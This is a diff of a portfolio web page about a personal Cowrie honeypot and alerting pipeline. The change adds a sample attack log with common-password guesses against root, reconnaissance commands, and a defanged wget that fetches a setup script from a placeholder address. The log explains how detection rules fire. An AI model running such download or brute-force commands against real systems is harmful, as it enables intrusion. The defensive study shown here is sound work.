@@ -46,8 +46,9 @@
       content="https://security-vu.netlify.app/images/portfolio-hero-v3.webp"
     />
     <link rel="stylesheet" href="css/style.css" />
-    <link rel="stylesheet" href="css/editorial.css?v=20261226-brief" />
+    <link rel="stylesheet" href="css/editorial.css?v=20261226-proof" />
     <link rel="stylesheet" href="css/projects.css?v=20261101-projects1" />
+    <link rel="stylesheet" href="css/triage.css?v=20261226-proof" />
     <script type="application/ld+json">
       {
         "@context": "https://schema.org",
@@ -149,33 +150,39 @@
       </div>
       <section class="project-block">
         <h2 class="block-label">Why it exists</h2>
-        <p class="block-body">
-          I wanted to practise the work of a SOC analyst: spot an attack, check the evidence and explain what a defender should do. A decoy gives me sessions to investigate without putting anyone's data at risk.
-        </p>
+        <p class="block-body">I wanted to practise the work of a SOC analyst: spot an attack, check the evidence and explain what a defender should do. A decoy gives me sessions to investigate without putting anyone's data at risk.</p>
       </section>
       <section class="project-block">
-        <h2 class="block-label">How it works</h2>
-        <p class="block-body">
-          Cowrie pretends to be a Linux server. A Python collector follows its log and sends each event to a private FastAPI service, which stores it in SQLite and runs the rules. An export script removes sensitive details and writes the one file the public site reads.
-        </p>
+        <h2 class="block-label">How an attack becomes an alert</h2>
+        <ol class="flow"><li class="sealed"><strong>Decoy</strong>Cowrie pretends to be a Linux server. Its network has no way out.</li><li><strong>Collector</strong>Python follows the log and remembers its place.</li><li><strong>Rules</strong>FastAPI stores events in SQLite and checks four rules.</li><li><strong>Public site</strong>Gets a cleaned file with sample data only.</li></ol>
       </section>
       <section class="project-block">
-        <h2 class="block-label">What it detects</h2>
-        <p class="block-body">
-          Repeated password guesses, one source trying many usernames, commands run after a login, and attempted downloads. Each rule is mapped to a MITRE ATT&amp;CK technique. The original rules for SSH logs and suspicious web requests still work.
-        </p>
+        <h2 class="block-label">Reading one alert</h2>
+        <p class="block-body">The brute force rule fires when one address fails five times in ten minutes. This sample session set it off on the fifth line.</p><div class="log-notes"><ol class="log" aria-label="Evidence">          <li><time>03:12:09</time><span>root / 123456</span><span>rejected</span></li>
+          <li><time>03:12:11</time><span>root / root</span><span>rejected</span></li>
+          <li><time>03:12:13</time><span>root / 12345678</span><span>rejected</span></li>
+          <li><time>03:12:15</time><span>root / qwerty</span><span>rejected</span></li>
+          <li><time>03:12:17</time><span>root / hidden</span><span>rejected</span></li>
+          <li data-key><time>03:12:20</time><span>root / password</span><span>accepted</span></li>
+          <li data-key><time>03:12:22</time><span>uname -a</span><span></span></li>
+          <li><time>03:12:25</time><span>cat /proc/cpuinfo | grep model</span><span></span></li>
+          <li data-key><time>03:12:31</time><span>wget hxxp://198[.]51[.]100[.]x/setup.sh</span><span>failed</span></li></ol></div><ul class="notes"><li><strong>The fifth failure raises the alert.</strong> Counting uses the time each event happened, so a delayed log can’t look like a fast attack.</li><li><strong>The accepted login changes the priority.</strong> Five failures are common. Five failures and then a success needs someone now.</li><li><strong>The commands raise a second alert,</strong> mapped to T1059.004 Unix Shell, and the download raises a third, mapped to T1105 Ingress Tool Transfer.</li></ul>
+      </section>
+      <section class="project-block">
+        <h2 class="block-label">What went wrong</h2>
+        <p class="block-body">My first way of stopping the decoy reaching the internet did not work. I turned off Docker’s address translation, tested it, and the decoy could still get out. I changed the design to a sealed network with a small relay that lets visitors in.</p><p class="block-body">A script now checks the seal every time the decoy starts. It also tests a container that is allowed out, to prove the check can spot a leak.</p>
       </section>
       <section class="project-block">
         <h2 class="block-label">Keeping it safe</h2>
-        <p class="block-body">
-          The decoy sits on a network with no way out, and a script tests that every time it starts. Uncommon passwords are dropped before they are stored, because attackers sometimes try real people's leaked ones. IP addresses are shortened, links are broken, and attacker text is only ever shown as plain text.
-        </p>
+        <p class="block-body">Uncommon passwords are dropped before they are stored, because attackers sometimes try real people's leaked ones. IP addresses are shortened, links are broken, and attacker text is only ever shown as plain text.</p>
       </section>
       <section class="project-block">
-        <h2 class="block-label">Verification and limits</h2>
-        <p class="block-body">
-          167 automated tests cover parsing, repeated events, all four rules, redaction and script injection. I also attacked the decoy with the API switched off, and no events were lost. The public site shows sample data processed by the real rules. The decoy runs on my own computer and has never been open to the internet.
-        </p>
+        <h2 class="block-label">Testing and limits</h2>
+        <p class="block-body">167 automated tests cover parsing, repeated events, all four rules, redaction and script injection. I also attacked the decoy with the API switched off, and no events were lost. The decoy runs on my own computer and has never been open to the internet.</p>
+      </section>
+      <section class="project-block">
+        <h2 class="block-label">What I’d improve</h2>
+        <p class="block-body">I’d add a rule for a successful login that follows several failures. It matters more than failures alone, and no rule covers it yet. After that, old data should delete itself on a schedule.</p>
       </section>
     </main>
 
